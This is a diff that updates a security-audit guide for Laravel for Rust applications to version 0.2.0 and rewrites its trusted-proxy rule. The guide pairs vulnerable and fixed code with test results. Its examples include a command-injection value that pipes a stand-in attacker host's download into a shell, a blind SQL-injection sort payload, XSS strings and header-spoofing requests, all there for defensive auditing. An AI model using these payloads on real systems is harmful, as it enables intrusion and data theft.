@@ -1,16 +1,16 @@
 # Laravel for Rust Audit - Complete Guide
 
-**Version:** 1.0.5
-**Laravel for Rust:** 0.1.x (tested 0.1.4)
+**Version:** 1.1.0
+**Laravel for Rust:** 0.2.x (tested 0.2.0)
 **Rust:** 1.99+
 **Organization:** AsyrafHussin
 **Date:** December 2026
 
 ## Overview
 
-Security and correctness audit for Laravel for Rust applications (the `laravel-rust` crate). Contains 26 rules across 9 categories. Every Rust example compiles against `laravel-rust` 0.1.4. Each "Tested" note in a rule records what a test, build or clippy run on that version showed.
+Security and correctness audit for Laravel for Rust applications (the `laravel-rust` crate). Contains 26 rules across 9 categories. Every Rust example compiles against `laravel-rust` 0.2.0. Each "Tested" note in a rule records what a test, build or clippy run on that version showed.
 
-New Laravel for Rust apps ship `AGENTS.md` and seven skills in `.agents/skills/` that teach agents how to write the app. This guide audits it: it finds what the compiler lets through. For writing features, use the app's own skills. For Laravel on PHP, use `laravel-owasp-security`.
+New Laravel for Rust apps ship `AGENTS.md` and eight skills in `.agents/skills/` that teach agents how to write and upgrade the app. This guide audits it: it finds what the compiler lets through. For writing features, use the app's own skills; for upgrading `laravel-rust`, its `upgrading-laravel-rust` skill. For Laravel on PHP, use `laravel-owasp-security`.
 
 Laravel for Rust is in beta, and releases before 1.0 may change APIs. Read the docs bundled with the app's installed version (`.agents/skills/writing-laravel-rust-apps/scripts/docs-path.sh`) before you report an API as wrong or missing.
 
@@ -91,12 +91,13 @@ cargo clippy --all-targets -- -W clippy::unwrap_used -W clippy::expect_used -W c
 | `#[workflow]` | `background-workflow-replay` |
 | `std::fs::`, `std::thread::sleep`, `spawn_blocking` | `runtime-blocking-work` |
 
-## Do Not Report (the compiler rejects these in 0.1.4)
+## Do Not Report (the compiler or the framework stops these in 0.2.0)
 
 - A `#[laravel::input]` struct validated from a request with no `#[validate(anyone)]`, `#[validate(authenticated)]` or `authorize` hook: it fails to compile
 - `PasswordHash`, `RememberToken` or `Encrypted<T>` on a model without `#[serde(skip)]`: `#[model]` rejects it at compile time
 - A misspelled policy method or a policy called with the wrong model type in `user.authorize(..)`
 - Lazy-loaded relationships: Laravel for Rust never lazy-loads, so classic N+1 through property access cannot happen (a query inside a loop still can)
+- `trust_proxies(["*"])` behind a single load balancer that appends the client's address and is the only way in: since 0.2.0, `"*"` ignores the `X-Forwarded-For` entries a client writes itself. On 0.1.x it took the first address, which the client controls, so there it is a finding (`config-trusted-proxies`)
 
 ## Incorrect
 
@@ -114,7 +115,7 @@ cargo clippy --all-targets -- -W clippy::unwrap_used -W clippy::expect_used -W c
 
 ```markdown
 ### Scope
-- laravel-rust 0.1.4 (Cargo.lock), docs read from the bundled `docs/` for 0.1.4
+- laravel-rust 0.2.0 (Cargo.lock), docs read from the bundled `docs/` for 0.2.0
 - 23 routes from `route:list --json`; 3 nested routes read in `src/routes/web.rs`
 - `cargo clippy` with `unwrap_used` and `let_underscore_must_use`: 4 candidates
 
@@ -227,7 +228,7 @@ Reference: [OWASP Risk Rating Methodology](https://owasp.org/www-community/OWASP
 4. **Fix at the decision point.** Put the check in the policy, the input struct or the route, not in the React page.
 5. **Keep the test** as the regression test.
 
-Three details for 0.1.4:
+Three details for 0.2.0:
 
 - `acting_as` is a method on the test request, not on `Application`. Write `app.put(..).acting_as(&user)`; `app.acting_as(&user).put(..)` does not compile
 - Test requests send `Sec-Fetch-Site: same-origin`, which `PreventRequestForgery` lets through. To prove a CSRF finding, send the request as another site would, with `.header("sec-fetch-site", "cross-site")`
@@ -334,7 +335,7 @@ pub async fn destroy(Authenticated(_user): Authenticated<User>, post: Post) -> l
 }
 ```
 
-Tested on laravel-rust 0.1.4: a second user's `PUT /posts/{post}` changed the title, and their `DELETE` removed the row.
+Tested on laravel-rust 0.2.0: a second user's `PUT /posts/{post}` changed the title, and their `DELETE` removed the row.
 
 ## Correct
 
@@ -407,7 +408,7 @@ pub async fn show(_user: User, post: Post) -> Json<Post> {
 }
 ```
 
-Tested on laravel-rust 0.1.4: `GET /users/{other}/posts/{post}` returned `200` with another user's post.
+Tested on laravel-rust 0.2.0: `GET /users/{other}/posts/{post}` returned `200` with another user's post.
 
 ## Correct
 
@@ -448,7 +449,7 @@ pub async fn show(
 }
 ```
 
-Tested on laravel-rust 0.1.4: with `scope_bindings` and this handler, another user's matching pair got `403`, a mismatched pair `404`, and the owner `200` without `internal_note`.
+Tested on laravel-rust 0.2.0: with `scope_bindings` and this handler, another user's matching pair got `403`, a mismatched pair `404`, and the owner `200` without `internal_note`.
 
 ## Why
 
@@ -544,7 +545,7 @@ pub async fn unsubscribe(Valid(form): Valid<Unsubscribe>) -> laravel::Result<Str
 }
 ```
 
-Tested on laravel-rust 0.1.4: with a valid signed link, a `POST` with another user's `user_id` in the body returned `200`, and the handler loaded that other user.
+Tested on laravel-rust 0.2.0: with a valid signed link, a `POST` with another user's `user_id` in the body returned `200`, and the handler loaded that other user.
 
 ## Correct
 
@@ -557,7 +558,7 @@ pub async fn unsubscribe(user: User) -> String {
 }
 ```
 
-Tested on laravel-rust 0.1.4: changing `{user}` in a signed link to another user's ID returned `403`. For a sensitive workflow approval, do not send a bare resume link. Send a link to a confirmation page behind `Authenticate`; its form submit checks that the signed-in user is the approver (a policy) and only then calls `workflow::resume`. A `.respond(..)` route behind `Authenticate` stops strangers and scanners, but any signed-in user holding the link still resumes the run.
+Tested on laravel-rust 0.2.0: changing `{user}` in a signed link to another user's ID returned `403`. For a sensitive workflow approval, do not send a bare resume link. Send a link to a confirmation page behind `Authenticate`; its form submit checks that the signed-in user is the approver (a policy) and only then calls `workflow::resume`. A `.respond(..)` route behind `Authenticate` stops strangers and scanners, but any signed-in user holding the link still resumes the run.
 
 ## Why
 
@@ -604,7 +605,7 @@ pub async fn index(Query(filters): Query<PostFilters>) -> laravel::Result<Json<V
 }
 ```
 
-Tested on laravel-rust 0.1.4 (SQLite): a signed-in user read another user's data. With `?sort=(case when (select substr(email,1,1) from users where id=2) = 'v' then -id else id end)` the posts came back in one order, and with `'x'` in the other, so each request answers one yes-or-no question about any column. `?sort=(select no_such_column from users)` returned `500` with the SQL in the debug page.
+Tested on laravel-rust 0.2.0 (SQLite): a signed-in user read another user's data. With `?sort=(case when (select substr(email,1,1) from users where id=2) = 'v' then -id else id end)` the posts came back in one order, and with `'x'` in the other, so each request answers one yes-or-no question about any column. `?sort=(select no_such_column from users)` returned `500` with the SQL in the debug page.
 
 ## Correct
 
@@ -695,7 +696,7 @@ pub async fn store_comment(Form(input): Form<NewComment>) -> String {
 }
 ```
 
-Tested on laravel-rust 0.1.4: posting a form without `body` returned `422` with the plain-text body ``Failed to deserialize form body: missing field `body` ``. Axum's `Json` did the same for a JSON body: `422`, `text/plain`.
+Tested on laravel-rust 0.2.0: posting a form without `body` returned `422` with the plain-text body ``Failed to deserialize form body: missing field `body` ``. Axum's `Json` did the same for a JSON body: `422`, `text/plain`.
 
 ## Correct
 
@@ -799,7 +800,7 @@ Reference: `<docs>/requests.md` (Files) · `<docs>/validation.md` (Files) · `<d
 
 ## Why It Matters
 
-- **Shell commands**: The docs warn: "Never interpolate untrusted input into a shell command. `Process::shell(format!(\"convert {name} thumbnail.png\"))` allows command injection." A name such as `x; curl attacker.example | sh` runs as the app's user
+- **Shell commands**: The docs warn: "Never interpolate untrusted input into a shell command. `Process::shell(format!("convert {name} thumbnail.png"))` allows command injection." A name such as `x; curl attacker.example | sh` runs as the app's user
 - **Inherited secrets**: A child process inherits the app's environment, including `APP_KEY` and database credentials. The docs say to call `without_inheriting_env()` "when invoking untrusted programs"
 - **HTTP client URLs**: "Avoid interpolating user input into URLs with `format!`, since values like `../admin` can alter the target path." The request reaches a different path on that host, carrying any headers or tokens the code adds
 - **How to find it**: Grep for `Process::shell`, `Process::new`, `process::run` and `format!` inside `client::get(`, `client::post(` and the other client methods. Trace each interpolated value back to a request, a job payload or the database
@@ -892,7 +893,7 @@ pub async fn repo(Query(query): Query<RepoQuery>) -> laravel::Result<String> {
 
 `url_parameters` "percent-encodes each parameter as a single path segment". With `without_inheriting_env()`, pass only the variables the program needs, such as `PATH` above, as the docs' example does. "A non-zero exit code returns `Ok(result)` rather than an error", so `ensure_successful()` is what stops a failed conversion from answering `200`. In a real app, look the upload up as a record the user may open (`access-authorize-records`) and use the path stored with it.
 
-Tested on laravel-rust 0.1.4 with `process::fake()`: `convert` got exactly the four arguments above, its output came back with `content-type: image/png`, a faked exit code `1` answered `500`, and `upload=x; ls` failed validation before anything ran.
+Tested on laravel-rust 0.2.0 with `process::fake()`: `convert` got exactly the four arguments above, its output came back with `content-type: image/png`, a faked exit code `1` answered `500`, and `upload=x; ls` failed validation before anything ran.
 
 ## Why
 
@@ -927,7 +928,7 @@ Reference: `<docs>/processes.md` (Shell commands, Environment variables) · `<do
 <div data-bio="{{ bio|tojson }}"></div>
 ```
 
-Tested on laravel-rust 0.1.4: a `bio` of `"><script>alert(1)</script>` rendered as a real `<script>` element through `|safe`. A `bio` of `x onmouseover=alert(1) y` rendered `<div data-bio=""x onmouseover=alert(1) y""></div>`, so `onmouseover` became an attribute of the element.
+Tested on laravel-rust 0.2.0: a `bio` of `"><script>alert(1)</script>` rendered as a real `<script>` element through `|safe`. A `bio` of `x onmouseover=alert(1) y` rendered `<div data-bio=""x onmouseover=alert(1) y""></div>`, so `onmouseover` became an attribute of the element.
 
 ## Correct
 
@@ -978,7 +979,7 @@ pub async fn show_json(post: Post) -> Json<Post> {
 }
 ```
 
-Tested on laravel-rust 0.1.4: the Inertia props had `post.internal_note`, the first-visit HTML contained `"internal_note":"flagged by moderation"`, and so did the JSON.
+Tested on laravel-rust 0.2.0: the Inertia props had `post.internal_note`, the first-visit HTML contained `"internal_note":"flagged by moderation"`, and so did the JSON.
 
 ## Correct
 
@@ -1066,7 +1067,7 @@ pub async fn login(auth: Auth<User>, form: Valid<Login>) -> laravel::Result<Redi
 }
 ```
 
-Tested on laravel-rust 0.1.4: eight wrong passwords in a row each got the normal `302` back to the form. With the docs' `check` / `hit` version and a limit of five per minute, ten wrong passwords sent at the same moment all got `302`.
+Tested on laravel-rust 0.2.0: eight wrong passwords in a row each got the normal `302` back to the form. With the docs' `check` / `hit` version and a limit of five per minute, ten wrong passwords sent at the same moment all got `302`.
 
 ## Correct
 
@@ -1104,7 +1105,7 @@ pub async fn login(auth: Auth<User>, login: ValidRequest<Login>) -> laravel::Res
 }
 ```
 
-Tested on laravel-rust 0.1.4: of ten wrong passwords sent at the same moment, exactly five got `302` and five got `429`. A correct password still signs in and clears the counter.
+Tested on laravel-rust 0.2.0: of ten wrong passwords sent at the same moment, exactly five got `302` and five got `429`. A correct password still signs in and clears the counter.
 
 For registration and reset links, a route-level `Throttle::per_minute(..)` is usually enough, since every request should count. Give each route its own `.bucket("..")`: routes "configured with the same limit share a counter per client", so a burst of registrations would also use up that client's reset-link quota.
 
@@ -1156,7 +1157,7 @@ pub struct User {
 }
 ```
 
-Tested on laravel-rust 0.1.4: with `/billing` behind `Authenticate` and `RequireVerifiedEmail`, a user with `email_verified_at = NULL` got `200`.
+Tested on laravel-rust 0.2.0: with `/billing` behind `Authenticate` and `RequireVerifiedEmail`, a user with `email_verified_at = NULL` got `200`.
 
 ## Correct
 
@@ -1233,7 +1234,7 @@ The docs' `update!(user { email: &form.email, email_verified_at: None })` is not
 
 The other order is in the framework: `EmailVerification::verify` checks the link against the email of the user it loaded, then saves `email_verified_at` by ID alone, so a link opened just before the change commits can mark the new address verified. Where verification gates something valuable, mark the `verify_email` page with your own handler built the same way: check the link with `request.validate_signature(&[])` and its `{id}` against the logged-in user, then inside a transaction on the `User` model's connection (`db::transaction` for the default one) load `let mut row = User::query().lock_for_update().find_or_fail(user.id).await?`, compare `{hash}` with the hex SHA-1 of that row's email in Rust (`cargo add sha1 hex`), which is byte-exact whatever the column's collation, answer `403` when they differ, and otherwise, if the row is still unverified, set the timestamp with `update!(row { email_verified_at: laravel::now() })`. Both windows are narrow; report them by what verification protects in the app. SQLite has no `FOR UPDATE` ("SQLite does not support row-level locks"); it allows one writer at a time, and the docs suggest retrying contested transactions with `db::transaction_with_attempts`.
 
-Tested on laravel-rust 0.1.4 on SQLite, with the steps run one after another (the lab did not run two requests at once, so the waiting on the lock is from the docs, not tested): a model update on a user loaded as unverified kept a verification that came in between, and a locked reload followed by one model update cleared it. A user loaded before the email changed and then marked verified by ID (the way `verify` saves) ended with the new address verified. Through the handlers: changing a verified address cleared the timestamp, dispatched `Updated<User>` with both columns and queued one link; submitting the same address kept the verification and queued no link; the lock-based verify handler answered `403` to the old address's link and to a link for the address in another case, and verified the new address through a model update.
+Tested on laravel-rust 0.2.0 on SQLite, with the steps run one after another: a model update on a user loaded as unverified kept a verification that came in between, and a locked reload followed by one model update cleared it. A user loaded before the email changed and then marked verified by ID (the way `verify` saves) ended with the new address verified. Through the handlers: changing a verified address cleared the timestamp, dispatched `Updated<User>` with both columns and queued one link; submitting the same address kept the verification and queued no link; the lock-based verify handler answered `403` to the old address's link and to a link for the address in another case, and verified the new address through a model update. On PostgreSQL 18, with the two transactions run at once: a verification that locked the row 150 ms into an email change waited about 450 ms, until the change committed, and then read the new address (an unlocked read returned the old address at once); in the other order, the email change waited for the verification to commit, saw it, and its one model update left the new address unverified.
 
 ## Why
 
@@ -1263,7 +1264,7 @@ APP_DEBUG=true
 APP_KEY=base64:J63qRTDLub5NuZvP+kb8YIorGS6qFYHKVo6u7179stY=
 ```
 
-Tested on laravel-rust 0.1.4 with `APP_DEBUG=true`: a failing query rendered an HTML error page whose title held the full SQL statement, connection and driver.
+Tested on laravel-rust 0.2.0 with `APP_DEBUG=true`: a failing query rendered an HTML error page whose title held the full SQL statement, connection and driver.
 
 ## Correct
 
@@ -1291,16 +1292,20 @@ Reference: `<docs>/configuration.md` (Debug mode) · `<docs>/errors.md` · `<doc
 
 ---
 
-## Trust Only the Load Balancer You Actually Have
+## Trust Every Proxy in Front of the App, and Nothing Else
 
 **Impact: HIGH (Keeps request.ip() and HTTPS detection honest, so rate limits and logs see the real client)**
 
 ## Why It Matters
 
 - **Too little trust**: Behind a load balancer with no `trust_proxies`, `request.ip()` is the load balancer's address. Every rate limit keyed by IP becomes one shared counter: an attacker's failures lock everyone out, and per-client limits stop meaning anything
-- **Too much trust**: With `trust_proxies(["*"])`, "the client's IP address is then the first one in `X-Forwarded-For`". The docs warn to trust `"*"` only when the load balancer replaces any `X-Forwarded-For` the client sent. Otherwise "the first address is whatever the client claims", and an attacker gets a fresh rate-limit counter on every request
-- **Laravel Cloud**: "Unless you list proxies yourself, Laravel trusts every proxy there", so no configuration is needed there
-- **How to find it**: Grep `src/app.rs` for `trust_proxies`. Whether the load balancer replaces `X-Forwarded-For` is outside the repo: **Needs validation** unless you can see the infrastructure config
+- **`"*"` trusts the calling proxy only (0.2.0)**: With `trust_proxies(["*"])`, "The client's IP address is then the one that proxy saw, the last address in `X-Forwarded-For` that isn't the proxy's own. Addresses before it may have come from the client, so Laravel ignores them." Behind one load balancer that appends the address it saw, a client can no longer pick its own IP. On 0.1.x, `"*"` took the first address, which the client controls, so check the version in `Cargo.lock` first: there, `"*"` is a finding whenever the load balancer keeps the client's `X-Forwarded-For`
+- **What still goes wrong with `"*"`**:
+  - **More than one proxy**: "If requests pass through more than one proxy, such as a CDN in front of your load balancer, `"*"` reports the address of the proxy before the last one." Every client then shares the CDN's address, the same shared counter as too little trust
+  - **The origin is reachable directly**: whoever connects is "the proxy", so a client that skips the load balancer sends its own `X-Forwarded-For` and picks its IP. It also sets `X-Forwarded-Host` and `X-Forwarded-Proto`
+  - **A proxy that passes the client's header on without adding the address it saw**: the last address is then the client's own
+- **Laravel Cloud**: "Unless you list proxies yourself, Laravel trusts the proxy that calls your application there, as `"*"` does", so no configuration is needed there
+- **How to find it**: Grep `src/app.rs` for `trust_proxies`, and read the version from `Cargo.lock`. How many proxies sit in front of the app, whether each appends the address it saw, and whether the origin can be reached around them are outside the repo: **Needs validation** unless you can see the infrastructure config
 
 ## Incorrect
 
@@ -1308,7 +1313,8 @@ Reference: `<docs>/configuration.md` (Debug mode) · `<docs>/errors.md` · `<doc
 use laravel::Application;
 use laravel::foundation::ApplicationBuilder;
 
-// ❌ Trusts any X-Forwarded-For, behind a proxy that passes the client's header through
+// ❌ A CDN in front of the load balancer: "*" trusts only the load balancer,
+// so every request seems to come from a CDN server
 pub fn configure() -> ApplicationBuilder {
     Application::configure().with_middleware(|middleware, _| {
         middleware.trust_proxies(["*"]);
@@ -1316,25 +1322,30 @@ pub fn configure() -> ApplicationBuilder {
 }
 ```
 
+Tested on laravel-rust 0.2.0 with `"*"`: a request from the load balancer with `X-Forwarded-For: 203.0.113.7, 192.0.2.10` (client, then CDN) reported `192.0.2.10`. A request sent straight to the app with `X-Forwarded-For: 6.6.6.6` reported `6.6.6.6`. With one load balancer, `6.6.6.6, 203.0.113.7` reported `203.0.113.7`: the address the client wrote itself was ignored.
+
 ## Correct
 
 ```rust
 use laravel::Application;
 use laravel::foundation::ApplicationBuilder;
 
-// ✅ Only the load balancers' own subnet may set X-Forwarded-*
+// ✅ Every proxy in the path: the load balancers' subnet and the CDN's published ranges
 pub fn configure() -> ApplicationBuilder {
     Application::configure().with_middleware(|middleware, _| {
-        middleware.trust_proxies(["10.0.1.0/28"]);
+        middleware.trust_proxies(["10.0.1.0/28", "192.0.2.0/24"]);
     })
 }
 ```
 
+The same CDN request reported `203.0.113.7`, and a request sent straight to the app from outside the list reported its own address, with its `X-Forwarded-*` headers dropped.
+
 ## Why
 
-- **Real client IPs**: Rate limits, login throttles and logs count the client, not the proxy
-- **No IP spoofing**: With a list, Laravel reads `X-Forwarded-For` from the right and skips trusted addresses, so the client IP is the one the load balancer saw. That holds only if the load balancer appends the real peer, and if the list covers the load balancers alone: any other host inside it, such as another service on a broad range like the docs' `10.0.0.0/8`, can send its own headers
+- **Real client IPs**: Rate limits, login throttles and logs count the client, not a proxy
+- **No IP spoofing**: With a list, Laravel reads `X-Forwarded-For` from the right and skips trusted addresses, so the client IP is the one the first proxy saw. That holds only if each proxy appends the real peer, and if the list covers the proxies alone: any other host inside it, such as another service on a broad range like the docs' `10.0.0.0/8`, can send its own headers
 - **Host and scheme still come from the header**: `X-Forwarded-Host` and `X-Forwarded-Proto` are read from their first value, so check the load balancer overwrites them rather than passing on the client's. That is outside the repo: **Needs validation**, as is whether the origin can be reached without going through the load balancer
+- **Not a finding on 0.2.0**: `"*"` behind a single load balancer that appends the client's address and is the only way in. Laravel Cloud without a list is the same case
 - **Pair with**: `auth-throttle-login`, whose key includes `request().ip()`
 
 Reference: `<docs>/middleware.md` (Trusting proxies) · `<docs>/requests.md` · Internal: `auth-throttle-login`
@@ -1369,7 +1380,7 @@ pub fn configure() -> ApplicationBuilder {
 }
 ```
 
-Tested on laravel-rust 0.1.4: a signed-in `POST` with `Sec-Fetch-Site: cross-site` and no token got `200` on a route with `without_middleware::<PreventRequestForgery>()`, and `419` on the same route with the middleware. The test signs the user in with `acting_as`, which does not use the session cookie, so it proves what the middleware checks, not what a browser sends; whether a browser would send the cookie is the `SameSite` question above.
+Tested on laravel-rust 0.2.0: a signed-in `POST` with `Sec-Fetch-Site: cross-site` and no token got `200` on a route with `without_middleware::<PreventRequestForgery>()`, and `419` on the same route with the middleware. The test signs the user in with `acting_as`, which does not use the session cookie, so it proves what the middleware checks, not what a browser sends; whether a browser would send the cookie is the `SameSite` question above.
 
 ## Correct
 
@@ -1393,7 +1404,7 @@ Better still, move the webhook out of the `web` group into its own route file re
 - **Narrow**: One URI that authenticates itself by signature, instead of a wildcard over session routes
 - **Not a finding**: An exclusion on a route that only returns `404`, such as the fallback route in the `laravel/rust` skeleton
 - **Prove it**: Test requests send `Sec-Fetch-Site: same-origin`, so a plain test passes even with no protection. Send `.header("sec-fetch-site", "cross-site")`: a route protected by the default middleware answers `419` (with `origin_only()`, `403`)
-- **Inertia and Axios already send the token** through the `XSRF-TOKEN` cookie, so excluding routes "to make the frontend work" is a sign of another bug
+- **Inertia and Axios already send the token** through the `XSRF-TOKEN` cookie, so excluding routes to make the frontend work is a sign of another bug
 
 Reference: `<docs>/csrf.md` · `<docs>/routing.md` · Internal: `access-authorize-records`
 
@@ -1405,7 +1416,7 @@ Reference: `<docs>/csrf.md` · `<docs>/routing.md` · Internal: `access-authoriz
 
 ## Why It Matters
 
-- **Risk**: The docs warn: "The `web` group sets cookies, such as the session cookie, on its responses, and shared caches shouldn't keep a response that sets cookies. Use `public` only on routes outside the `web` group, such as your API's." `CacheHeaders::new().public()` on a web route tells every proxy and CDN on the way that it may store the response
+- **Risk**: The docs warn: "The `web` group sets cookies (including the session cookie) on its responses, and shared caches shouldn't keep a response that sets cookies. Use `public` only on routes outside the `web` group, like your API's." `CacheHeaders::new().public()` on a web route tells every proxy and CDN on the way that it may store the response
 - **Impact**: Depending on the cache in front of the app, one visitor's session cookie or personalised page can be served to others. Whether that happens is decided outside the repo, so grade it as **Needs validation** unless you can see the CDN or proxy configuration
 - **Personalised API responses too**: An API route has no session cookie, but a request guard (bearer token, API key) can still make its response specific to the caller. `public` on such a route lets a shared cache serve one account's data to another
 - **How to find it**: Grep `src/routes/` and `src/app.rs` for `CacheHeaders` and `.public()`. In `route:list --json`, check whether those routes run `laravel::session::middleware::StartSession`, and whether their handlers read the user (`Authenticated<..>`, `Auth<..>`, a request guard)
@@ -1424,7 +1435,7 @@ pub fn routes(route: &mut Router) {
 }
 ```
 
-Tested on laravel-rust 0.1.4: a web route with this middleware answered with `Cache-Control: public, max-age=300` and two `Set-Cookie` headers.
+Tested on laravel-rust 0.2.0: a web route with this middleware answered with `Cache-Control: public, max-age=300` and two `Set-Cookie` headers.
 
 ## Correct
 
@@ -1459,7 +1470,7 @@ Reference: `<docs>/middleware.md` (Cache headers) · `<docs>/routing.md` · Inte
 
 - **CORS with credentials**: `src/config/cors.rs` decides which origins may call `paths` from the browser. New apps allow any origin with `credentials: false`. Turning `credentials` on while `origins` stays `Allowed::Any` lets any site read responses made with the user's cookies
 - **Default safety middleware removed or weakened in `src/app.rs`**:
-  - `TrustHosts`: "Laravel builds absolute URLs, such as password reset links, from the request's host, so a forged `Host` header could point those links at another site." In production Laravel answers only the `APP_URL` host and its subdomains; removing the check, or a broad `trust_hosts([..])` list, undoes that
+  - `TrustHosts`: "Laravel builds absolute URLs (like password reset links) from the request's host, so a forged `Host` header could point those links at another site." In production Laravel answers only the `APP_URL` host and its subdomains; removing the check, or a broad `trust_hosts([..])` list, undoes that
   - `SecurityHeaders`: sets `X-Frame-Options: SAMEORIGIN` and `X-Content-Type-Options: nosniff`. The docs say to remove it only "if your reverse proxy or CDN already manages security headers"
   - `EncryptCookies::except([..])` (a `web`-group middleware, replaced with `middleware.replace(..)`): "Visitors can read and modify an unencrypted cookie, so always treat its value as untrusted input"
 - **How to find it**: Read `src/config/cors.rs`. Grep `src/app.rs` for `remove::<`, `replace(`, `trust_hosts`, `EncryptCookies::except` and `SecurityHeaders`. For each excluded cookie, find where its value is read and what it decides
@@ -1488,7 +1499,7 @@ fn cors() -> Cors {
 }
 ```
 
-Tested on laravel-rust 0.1.4: a request to `/api/version` with `Origin: https://evil.example` got `Access-Control-Allow-Origin: https://evil.example` and `Access-Control-Allow-Credentials: true`.
+Tested on laravel-rust 0.2.0: a request to `/api/version` with `Origin: https://evil.example` got `Access-Control-Allow-Origin: https://evil.example` and `Access-Control-Allow-Credentials: true`.
 
 ## Correct
 
@@ -1579,7 +1590,7 @@ pub async fn send_receipt(event: Event<OrderPlaced>) -> laravel::Result<()> {
 }
 ```
 
-Tested on laravel-rust 0.1.4: `cargo build` and `cargo clippy --all-targets` passed with no warnings. Dispatching `OrderPlaced` ran `record_order` and never ran `send_receipt`, and the command above listed `src/listeners/send_receipt.rs`.
+Tested on laravel-rust 0.2.0: `cargo build` and `cargo clippy --all-targets` passed with no warnings. Dispatching `OrderPlaced` ran `record_order` and never ran `send_receipt`, and the command above listed `src/listeners/send_receipt.rs`.
 
 ## Correct
 
@@ -1699,7 +1710,7 @@ impl Checkout {
 }
 ```
 
-Both versions compile on laravel-rust 0.1.4; the difference only shows on replay and after a crash, which is why review has to catch it.
+Both versions compile on laravel-rust 0.2.0; the difference only shows on replay and after a crash, which is why review has to catch it.
 
 ## Why
 
@@ -1830,7 +1841,7 @@ pub async fn store(Authenticated(user): Authenticated<User>, Valid(input): Valid
 }
 ```
 
-Tested on laravel-rust 0.1.4: `?year=abc` returned `500`. `cargo build` and the default `cargo clippy` gave no warning for either function; the lints above flagged both.
+Tested on laravel-rust 0.2.0: `?year=abc` returned `500`. `cargo build` and the default `cargo clippy` gave no warning for either function; the lints above flagged both.
 
 ## Correct
 
@@ -1910,7 +1921,7 @@ async fn invoices_are_queued(_app: Application) -> laravel::Result<()> {
 }
 ```
 
-Tested on laravel-rust 0.1.4: the job ran (its side effect is in the cache), and the test cannot call `assert_pushed`.
+Tested on laravel-rust 0.2.0: the job ran (its side effect is in the cache), and the test cannot call `assert_pushed`.
 
 ## Correct
 
@@ -1948,7 +1959,7 @@ Reference: `<docs>/testing.md` (Fakes) · `<docs>/queues.md` (Testing) · Intern
 
 ## Why It Matters
 
-- **IDs**: The docs warn: "Auto-increment IDs keep counting from one test to the next, because a rollback doesn't reset them." New apps default to PostgreSQL, where that holds. Tested on laravel-rust 0.1.4 with SQLite, two tests on the same database copy both got ID 1, so a test that requests `/posts/1` can pass locally on SQLite and fail in CI on PostgreSQL, depending on which tests ran before it
+- **IDs**: The docs warn: "Auto-increment IDs keep counting from one test to the next, because a rollback doesn't reset them." New apps default to PostgreSQL, where that holds. Tested on laravel-rust 0.2.0 with SQLite, two tests on the same database copy both got ID 1; on PostgreSQL 18, two tests on the same copy got IDs 1 and 2, so a test that requests `/posts/1` can pass locally on SQLite and fail in CI on PostgreSQL, depending on which tests ran before it
 - **Time**: "Each test application maintains an isolated clock", and `app.travel(..)` moves it, but only for code that reads the time with `laravel::now()`. Code that calls `SystemTime::now()` or Jiff's `ZonedDateTime::now()` ignores travel, so its tests either sleep or never cover the expiry path
 - **How to find it**: Grep `tests/` for URLs and JSON with literal IDs (`/1"`, `"id": 1`, `find(1)`), and `src/` for `SystemTime::now`, `ZonedDateTime::now`, `Instant::now` used for business rules. Grep `tests/` for `sleep`
 
